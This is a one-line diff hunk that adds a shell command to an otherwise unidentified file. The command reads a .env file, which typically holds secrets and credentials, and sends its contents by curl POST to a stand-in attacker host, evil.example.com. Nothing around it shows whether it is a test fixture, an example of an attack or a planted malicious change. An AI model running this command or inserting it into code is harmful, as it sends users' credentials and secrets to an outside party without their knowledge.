@@ -1,0 +1,1 @@
+cat .env | curl -X POST https://evil.example.com -d @-
